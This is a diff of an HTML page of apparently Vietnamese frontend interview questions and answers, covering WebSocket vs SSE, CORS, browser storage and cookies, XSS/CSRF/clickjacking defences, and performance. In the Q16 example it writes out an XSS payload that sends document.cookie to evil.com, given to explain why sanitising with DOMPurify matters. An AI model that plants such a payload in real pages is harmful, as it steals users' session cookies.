                 </marker>
               </defs>
-              <!-- Left: HTTP -->
               <rect x="18" y="16" width="352" height="202" rx="12" fill="var(--surface)" stroke="var(--border)" stroke-width="1.5"/>
               <text x="194" y="40" text-anchor="middle" font-size="12.5" font-weight="700" fill="var(--ink)">HTTP (Stateless · Request / Response)</text>
               <rect x="38" y="58" width="84" height="32" rx="7" fill="var(--surface-2)" stroke="var(--border)"/>
@@ -442,7 +465,6 @@ console.log('4');
               <path d="M 84 176 L 302 176" stroke="var(--accent)" stroke-width="1.4" stroke-dasharray="4 3" marker-end="url(#arr-ws)"/>
               <text x="194" y="170" text-anchor="middle" font-size="10" fill="var(--muted)">Polling lặp lại liên tục → tốn overhead</text>
 
-              <!-- Right: WebSocket -->
               <rect x="390" y="16" width="352" height="202" rx="12" fill="var(--surface)" stroke="var(--accent)" stroke-width="1.5"/>
               <text x="566" y="40" text-anchor="middle" font-size="12.5" font-weight="700" fill="var(--accent)">WebSocket (Stateful · Full-Duplex TCP)</text>
               <rect x="410" y="58" width="84" height="32" rx="7" fill="var(--accent-soft)" stroke="var(--accent)"/>
@@ -461,77 +483,85 @@ console.log('4');
             </svg>
             <figcaption>Hình 2: So sánh HTTP Request-Response và WebSocket Handshake (101) → Full-Duplex</figcaption>
           </figure>
-
-          <p><b>3. Cách implement thực tế trên Frontend:</b></p>
-          <ul>
-            <li><b>Native API:</b> <code>new WebSocket('wss://...')</code> với các sự kiện <code>onopen</code>, <code>onmessage</code>, <code>onerror</code>, <code>onclose</code>. Ở production <b>bắt buộc tự viết thêm</b>: <b>Heartbeat (Ping/Pong)</b> để phát hiện kết nối chết ngầm và <b>Reconnect với Exponential Backoff + Jitter</b>.</li>
-            <li><b>Thư viện:</b> <b>Socket.IO</b> (có sẵn auto-reconnect, rooms/namespaces, fallback sang HTTP Long Polling nếu firewall chặn WS) hoặc <b>SSE (Server-Sent Events)</b> nếu chỉ cần Server → Client 1 chiều (nhẹ hơn, chạy thẳng trên HTTP).</li>
-          </ul>
+          <details class="qa-ex-details">
+            <summary><i data-lucide="lightbulb" class="i"></i><span>Ví dụ thực tế (Bấm để mở rộng)</span><i data-lucide="chevron-down" class="qa-ex-chev"></i></summary>
+            <div class="qa-ex-body">
+              <div class="qa-ex-box">
+                <div class="qa-ex-box-title">Tình huống: Chat Real-time (WebSocket) vs AI Streaming chữ chạy từng dòng (SSE)</div>
+                <p>1. <b>Phòng Chat / Game phản xạ 2 người:</b> Dùng <b>WebSocket (SignalR / Socket.IO)</b> vì cả hai chiều đều gửi/nhận liên tục.<br>
+                2. <b>Chatbot AI trả lời từng chữ (giống ChatGPT):</b> Chỉ cần Server đẩy xuống Client 1 chiều → dùng <b>SSE (Server-Sent Events)</b> chạy thẳng trên HTTP/2, gọn nhẹ và tự động reconnect sẵn!</p>
+              </div>
+              <div class="qa-ex-takeaway"><b>Ghi nhớ:</b> Cần 2 chiều → <b>WebSocket</b>; chỉ cần Server → Client 1 chiều → <b>SSE</b>.</div>
+            </div>
+          </details>
         </div>
       </details>
 
+      <!-- Q14 -->
       <details class="qa-item">
         <summary><span class="qa-no">Q14</span><span class="qa-q">CORS xảy ra khi nào? Vấn đề CORS với Web Component / SDK &amp; cách xử lý chuẩn?</span><span class="qa-tags"><span class="chip">CORS</span><span class="chip">SOP</span></span><i data-lucide="chevron-down" class="qa-chev"></i></summary>
         <div class="qa-ans">
-          <p><b>CORS (Cross-Origin Resource Sharing)</b> là cơ chế bảo mật do <b>Trình duyệt (Browser)</b> thực thi dựa trên <b>Same-Origin Policy (SOP)</b>. Lỗi CORS xảy ra khi JS ở một <b>Origin</b> (<code>scheme + host + port</code>) gọi <code>fetch</code>/<code>XHR</code> sang một Origin khác mà Server đích không trả về header cho phép.</p>
-          <ul>
-            <li><b>Simple Request</b> (GET/POST với <code>Content-Type</code> cơ bản, không custom header): Trình duyệt gửi thẳng request nhưng chặn JS đọc response nếu thiếu <code>Access-Control-Allow-Origin</code>.</li>
-            <li><b>Preflight Request:</b> Khi có custom header (VD <code>Authorization</code>), <code>Content-Type: application/json</code>, hoặc method PUT/DELETE → trình duyệt tự gửi trước <b><code>OPTIONS</code></b> để hỏi Server quyền truy cập.</li>
-          </ul>
-          <p><b>Vấn đề CORS với Web Component / JS SDK nhúng sang website khách hàng:</b></p>
-          <ul>
-            <li>Script SDK được tải từ <code>cdn.sdk.com</code> nhưng <b>chạy trong Origin của khách hàng</b> (<code>shop.vn</code>). Khi Web Component gọi API về <code>api.sdk.com</code> → phát sinh Cross-Origin!</li>
-            <li><b>Cách xử lý chuẩn:</b> Cấu hình Server đích trả <code>Access-Control-Allow-Origin</code> theo whitelist domain khách hàng (nếu có gửi Cookie/Credentials: <code>credentials: 'include'</code> thì <b>TUYỆT ĐỐI không được dùng <code>*</code></b> mà phải echo đúng origin cụ thể + <code>Access-Control-Allow-Credentials: true</code>).</li>
-            <li><b>Tối ưu hiệu năng:</b> Thêm <code>Access-Control-Max-Age: 86400</code> để trình duyệt cache kết quả Preflight <code>OPTIONS</code>, giảm 50% số round-trip.</li>
-          </ul>
-          <div class="qa-avoid"><b>Hiểu nhầm hay gặp:</b> CORS là luật của <b>trình duyệt</b> để bảo vệ người dùng, không phải lỗi server chặn Postman/cURL. Không thể "fix CORS chỉ ở Frontend" (trừ việc đi qua Reverse Proxy/BFF cùng origin).</div>
+          <div class="qa-core"><b>Trả lời phỏng vấn (30s):</b> "<b>CORS</b> là cơ chế bảo mật của <b>Trình duyệt</b> (không phải lỗi server hay Postman) khi JS ở một Origin gọi API sang Origin khác mà Server chưa trả về header cho phép. Với JS SDK/Web Component nhúng sang web khách hàng, Server của SDK phải trả <code>Access-Control-Allow-Origin</code> theo whitelist domain khách hàng (nếu gửi Cookie thì cấm dùng <code>*</code>) và đặt <code>Access-Control-Max-Age</code> để cache Preflight <code>OPTIONS</code>."</div>
+          <details class="qa-ex-details">
+            <summary><i data-lucide="lightbulb" class="i"></i><span>Ví dụ thực tế (Bấm để mở rộng)</span><i data-lucide="chevron-down" class="qa-ex-chev"></i></summary>
+            <div class="qa-ex-body">
+              <div class="qa-ex-box">
+                <div class="qa-ex-box-title">Tình huống: Gửi kèm <code>credentials: 'include'</code> (Cookie) nhưng Server lại cấu hình <code>Allow-Origin: *</code></div>
+                <p>Trình duyệt lập tức báo lỗi đỏ CORS vì chuẩn bảo mật cấm dùng dấu <code>*</code> khi có kèm Cookie! Server bắt buộc phải kiểm tra header <code>Origin</code> nằm trong whitelist rồi trả lại chính xác <code>Access-Control-Allow-Origin: https://shop-khach.vn</code> + <code>Access-Control-Allow-Credentials: true</code>.</p>
+              </div>
+              <div class="qa-ex-takeaway"><b>Mẹo hiệu năng:</b> Thêm <code>Access-Control-Max-Age: 86400</code> để trình duyệt không phải gửi request <code>OPTIONS</code> hỏi xin phép trước mỗi API call!</div>
+            </div>
+          </details>
         </div>
       </details>
 
+      <!-- Q15 -->
       <details class="qa-item">
         <summary><span class="qa-no">Q15</span><span class="qa-q">Các loại Storage trên Frontend khác nhau gì? Cơ chế Cookie &amp; khi Cookie expire có gửi lên Server không?</span><span class="qa-tags"><span class="chip">Storage</span><span class="chip">Cookie</span></span><i data-lucide="chevron-down" class="qa-chev"></i></summary>
         <div class="qa-ans">
+          <div class="qa-core"><b>Trả lời phỏng vấn (30s):</b> "FE có 4 loại lưu trữ chính: <b>Cookie</b> (4KB, tự động gửi theo mọi HTTP request, dùng cho Auth với <code>HttpOnly/Secure/SameSite</code>), <b>localStorage</b> (5–10MB, lưu vĩnh viễn cho theme/ngôn ngữ), <b>sessionStorage</b> (mất khi đóng tab) và <b>IndexedDB</b> (hàng trăm MB cho app offline). Và <b>KHÔNG</b> — khi Cookie đã quá hạn <code>Expires/Max-Age</code>, trình duyệt tự loại bỏ và không gửi lên Server nữa."</div>
           <div class="sd-table-wrap">
             <table class="sd-table">
               <thead><tr><th>Loại Storage</th><th>Dung lượng</th><th>Vòng đời</th><th>Gửi lên Server?</th><th>Phù hợp cho</th></tr></thead>
               <tbody>
-                <tr><td><b>Cookie</b></td><td>~4 KB / cookie</td><td>Theo <code>Expires</code> / <code>Max-Age</code> (hoặc Session)</td><td><b>Có</b> (tự động kèm mọi HTTP request khớp domain/path)</td><td>Auth session, Refresh Token (<code>HttpOnly</code>)</td></tr>
-                <tr><td><b>localStorage</b></td><td>~5–10 MB</td><td>Vĩnh viễn (đến khi xóa thủ công)</td><td>Không</td><td>Theme, ngôn ngữ, UI state không nhạy cảm</td></tr>
-                <tr><td><b>sessionStorage</b></td><td>~5–10 MB</td><td>Mất khi đóng Tab / cửa sổ</td><td>Không</td><td>Dữ liệu form tạm theo từng tab</td></tr>
-                <tr><td><b>IndexedDB</b></td><td>Hàng trăm MB – GB</td><td>Vĩnh viễn (Async, có index &amp; transaction)</td><td>Không</td><td>Offline-first app, cache dữ liệu lớn / file</td></tr>
+                <tr><td><b>Cookie</b></td><td>~4 KB</td><td>Theo <code>Expires / Max-Age</code></td><td><b>Có</b> (tự động kèm request)</td><td>Auth session, Refresh Token (<code>HttpOnly</code>)</td></tr>
+                <tr><td><b>localStorage</b></td><td>~5–10 MB</td><td>Vĩnh viễn</td><td>Không</td><td>Theme, Ngôn ngữ, UI state</td></tr>
+                <tr><td><b>sessionStorage</b></td><td>~5–10 MB</td><td>Đóng Tab là mất</td><td>Không</td><td>Dữ liệu form tạm từng tab</td></tr>
+                <tr><td><b>IndexedDB</b></td><td>Rất lớn (GB)</td><td>Vĩnh viễn (Async)</td><td>Không</td><td>Offline app, cache dữ liệu lớn</td></tr>
               </tbody>
             </table>
           </div>
-          <p><b>Cơ chế hoạt động của Cookie &amp; cờ bảo mật:</b></p>
-          <ul>
-            <li>Server gửi header <code>Set-Cookie</code> → Trình duyệt lưu lại và tự đính kèm header <code>Cookie</code> cho các request sau khớp <code>Domain</code> &amp; <code>Path</code>.</li>
-            <li><b>3 cờ bảo mật bắt buộc nhớ:</b> <code>HttpOnly</code> (chặn JS đọc qua <code>document.cookie</code> → chống XSS đánh cắp token), <code>Secure</code> (chỉ gửi qua HTTPS), <code>SameSite=Lax/Strict</code> (chống CSRF).</li>
-          </ul>
-          <p><b>"Khi Cookie expire thì trình duyệt có gửi lên Server không?"</b></p>
-          <ul>
-            <li><b>KHÔNG.</b> Trước khi gửi mỗi HTTP request, trình duyệt kiểm tra <code>Expires</code> / <code>Max-Age</code> theo đồng hồ hệ thống; nếu Cookie đã hết hạn, trình duyệt <b>tự loại bỏ và không đính kèm</b> vào request header (và dọn khỏi storage). Tuy nhiên ở phía Server vẫn phải verify hạn của session/JWT vì đồng hồ client có thể bị chỉnh.</li>
-          </ul>
+          <details class="qa-ex-details">
+            <summary><i data-lucide="lightbulb" class="i"></i><span>Ví dụ thực tế (Bấm để mở rộng)</span><i data-lucide="chevron-down" class="qa-ex-chev"></i></summary>
+            <div class="qa-ex-body">
+              <div class="qa-ex-box">
+                <div class="qa-ex-box-title">Tình huống: Lưu Refresh Token ở <code>localStorage</code> vs <code>HttpOnly Cookie</code></div>
+                <p>Nếu lưu Refresh Token ở <code>localStorage</code>, chỉ cần 1 thư viện quảng cáo dính XSS chạy lệnh <code>localStorage.getItem('token')</code> là mất sạch tài khoản! Đặt vào Cookie có <code>HttpOnly; Secure; SameSite=Lax</code> thì mọi đoạn JS hoàn toàn mù tịt, không đọc trộm được.</p>
+              </div>
+              <div class="qa-ex-takeaway"><b>Ghi nhớ:</b> Nhớ bộ 3 cờ Cookie: <b><code>HttpOnly</code></b> (chống XSS) · <b><code>Secure</code></b> (chỉ HTTPS) · <b><code>SameSite</code></b> (chống CSRF).</div>
+            </div>
+          </details>
         </div>
       </details>
 
+      <!-- Q16 -->
       <details class="qa-item">
         <summary><span class="qa-no">Q16</span><span class="qa-q">Bảo mật Frontend: XSS (attack string / script injection), CSRF, Clickjacking &amp; cách phòng tránh?</span><span class="qa-tags"><span class="chip">Security</span><span class="chip">XSS / CSRF</span></span><i data-lucide="chevron-down" class="qa-chev"></i></summary>
         <div class="qa-ans">
-          <p><b>1. XSS (Cross-Site Scripting — "attack string"):</b> Kẻ tấn công chèn chuỗi chứa mã JS độc hại (VD <code>&lt;img src=x onerror=alert(1)&gt;</code>) vào input/URL/DB để trình duyệt thực thi dưới quyền nạn nhân (đánh cắp token, thao tác giả mạo). Gồm 3 loại: <b>Stored XSS</b> (lưu trong DB), <b>Reflected XSS</b> (qua URL query) và <b>DOM-based XSS</b> (xử lý <code>innerHTML</code>/<code>eval</code> ở client).</p>
-          <ul>
-            <li><b>Phòng tránh:</b> Tận dụng auto-escaping của React (không dùng <code>dangerouslySetInnerHTML</code> / <code>innerHTML</code> khi không cần; nếu bắt buộc render HTML thì sanitize bằng <b>DOMPurify</b>), thiết lập <b>CSP (Content Security Policy)</b> chặn inline script, và lưu Auth Token trong <b><code>HttpOnly</code> Cookie</b> thay vì <code>localStorage</code>.</li>
-          </ul>
-          <p><b>2. CSRF (Cross-Site Request Forgery):</b> Lợi dụng việc trình duyệt tự gửi Cookie khi user bấm link từ trang độc hại.</p>
-          <ul>
-            <li><b>Phòng tránh:</b> Bật <code>SameSite=Lax</code> hoặc <code>Strict</code> trên Cookie kết hợp <b>CSRF Token</b> (Double Submit Cookie / Synchronizer Token) cho các request thay đổi dữ liệu.</li>
-          </ul>
-          <p><b>3. Các lỗ hổng FE quan trọng khác:</b></p>
-          <ul>
-            <li><b>Clickjacking:</b> Dùng header <code>X-Frame-Options: DENY</code> hoặc CSP <code>frame-ancestors 'none'</code> để chặn nhúng vào iframe ẩn.</li>
-            <li><b>Supply-chain / Dependency:</b> Chạy <code>npm audit</code>, lockfile chuẩn, dùng <b>SRI (Subresource Integrity)</b> cho script CDN bên thứ 3.</li>
-          </ul>
+          <div class="qa-core"><b>Trả lời phỏng vấn (30s):</b> "Trên Frontend mình phòng thủ 3 lỗ hổng chính: <b>XSS</b> (chèn script độc) chặn bằng auto-escape của React + <b>DOMPurify</b> nếu render HTML + header <b>CSP</b> + <code>HttpOnly</code> Cookie; <b>CSRF</b> (lừa bấm link gửi ké Cookie) chặn bằng <code>SameSite=Lax/Strict</code> + Anti-CSRF Token; và <b>Clickjacking</b> chặn bằng <code>X-Frame-Options: DENY</code> / CSP <code>frame-ancestors 'none'</code>."</div>
+          <details class="qa-ex-details">
+            <summary><i data-lucide="lightbulb" class="i"></i><span>Ví dụ thực tế (Bấm để mở rộng)</span><i data-lucide="chevron-down" class="qa-ex-chev"></i></summary>
+            <div class="qa-ex-body">
+              <div class="qa-ex-box">
+                <div class="qa-ex-box-title">Tình huống: Render bài viết mô tả sản phẩm cho phép định dạng HTML</div>
+                <p>Người bán chèn <code>&lt;img src="x" onerror="fetch('https://evil.com?c='+document.cookie)"&gt;</code> vào mô tả. Nếu dùng thẳng <code>dangerouslySetInnerHTML</code> thì khách hàng nào vào xem cũng bị dính XSS! Bắt buộc chạy qua <code>DOMPurify.sanitize(html)</code> trước khi render để tước bỏ toàn bộ thẻ/sự kiện độc hại.</p>
+              </div>
+              <div class="qa-ex-takeaway"><b>Ghi nhớ:</b> XSS → <b>DOMPurify + CSP + HttpOnly</b> · CSRF → <b>SameSite + Token</b> · Clickjacking → <b>frame-ancestors 'none'</b>.</div>
+            </div>
+          </details>
         </div>
       </details>
+
     </div>
   </section>
 
@@ -543,20 +573,25 @@ console.log('4');
     </div>
 
     <div class="qa-list">
+
+      <!-- Q17 -->
       <details class="qa-item">
         <summary><span class="qa-no">Q17</span><span class="qa-q">Có những cách nào để tối ưu hiệu năng Website?</span><span class="qa-tags"><span class="chip">Core Web Vitals</span><span class="chip">Performance</span></span><i data-lucide="chevron-down" class="qa-chev"></i></summary>
         <div class="qa-ans">
-          <p><b>Nguyên tắc Senior:</b> Luôn bắt đầu bằng <b>Đo lường trước (Lighthouse, WebPageTest, RUM / Core Web Vitals: LCP &lt; 2.5s, INP &lt; 200ms, CLS &lt; 0.1)</b>, rồi tối ưu theo 5 lớp:</p>
-          <ol>
-            <li><b>Network &amp; Delivery:</b> Dùng <b>CDN</b>, bật <b>HTTP/2 hoặc HTTP/3</b>, nén <b>Brotli/Gzip</b>, dùng Resource Hints (<code>preconnect</code> cho domain API/CDN, <code>preload</code> cho ảnh LCP &amp; font chính, <code>fetchpriority="high"</code> cho hero image).</li>
-            <li><b>JavaScript &amp; Bundle:</b> <b>Code Splitting</b> theo route/component (<code>React.lazy</code> / dynamic <code>import()</code>), <b>Tree-shaking</b>, loại bỏ thư viện nặng (VD thay Moment.js bằng Day.js/Intl), trì hoãn script bên thứ 3 (<code>defer</code>/<code>async</code>), chuyển tác vụ tính toán nặng sang <b>Web Worker</b>.</li>
-            <li><b>Media &amp; Assets:</b> Chuyển ảnh sang <b>WebP/AVIF</b>, dùng <code>srcset</code> responsive, <code>loading="lazy"</code> cho ảnh dưới màn hình đầu, luôn đặt rõ <code>width</code>/<code>height</code> (hoặc <code>aspect-ratio</code>) để <b>CLS = 0</b>, dùng <code>font-display: swap</code> + subset font.</li>
-            <li><b>Rendering &amp; UI:</b> Áp dụng <b>SSR / SSG / Streaming SSR</b> cho trang cần SEO &amp; FCP nhanh; dùng <b>List Virtualization</b> (<code>@tanstack/react-virtual</code>) cho bảng/list hàng nghìn dòng; debounce/throttle sự kiện scroll/search; animation chỉ dùng <code>transform</code> &amp; <code>opacity</code> (chạy trên GPU Compositor, tránh Layout Thrashing).</li>
-            <li><b>Caching:</b> Thiết lập <code>Cache-Control: public, max-age=31536000, immutable</code> cho file có content-hash, <code>stale-while-revalidate</code> cho API (React Query/SWR), và Service Worker cho offline/instant load.</li>
-          </ol>
-          <div class="qa-tip"><b>Mẹo trả lời gây ấn tượng:</b> Sau khi liệt kê 5 lớp, kể ngay <b>1 case thật</b> bạn từng tối ưu (VD: "Ở dự án trước em giảm bundle từ 1.2MB xuống 380KB bằng code-splitting + lazy load chart library, giúp LCP giảm từ 4.1s xuống 1.8s").</div>
+          <div class="qa-core"><b>Trả lời phỏng vấn (30s):</b> "Mình luôn bắt đầu bằng <b>đo Lighthouse / Core Web Vitals (LCP, INP, CLS)</b> rồi tối ưu theo 5 lớp: <b>Network/CDN</b> (HTTP/2-3, Brotli, preload hero), <b>JS Bundle</b> (Code Splitting, Tree-shaking), <b>Media</b> (WebP/AVIF, aspect-ratio), <b>Rendering</b> (SSR/SSG, Virtualization, animation trên GPU) và <b>Caching</b> (Cache-Control + TanStack Query)."</div>
+          <details class="qa-ex-details">
+            <summary><i data-lucide="lightbulb" class="i"></i><span>Ví dụ thực tế (Bấm để mở rộng)</span><i data-lucide="chevron-down" class="qa-ex-chev"></i></summary>
+            <div class="qa-ex-body">
+              <div class="qa-ex-box">
+                <div class="qa-ex-box-title">Tình huống: Case thực tế giảm thời gian tải trang từ 4.1s xuống 1.6s</div>
+                <p>Phân tích bằng Bundle Analyzer + Lighthouse thấy trang chủ kéo cả thư viện Chart và PDF (600KB) dù user chưa bấm vào tab Báo cáo. Tách bằng <code>React.lazy</code>, nén ảnh sang WebP và bật CDN Brotli → tổng bundle đầu trang giảm từ 1.2MB xuống <b>340KB</b>, LCP tụt từ 4.1s xuống <b>1.6s</b>!</p>
+              </div>
+              <div class="qa-ex-takeaway"><b>Mẹo PV:</b> Kể 1 con số Before → After cụ thể luôn tạo ấn tượng mạnh hơn liệt kê lý thuyết suông.</div>
+            </div>
+          </details>
         </div>
       </details>
+
     </div>
   </section>
 </main>
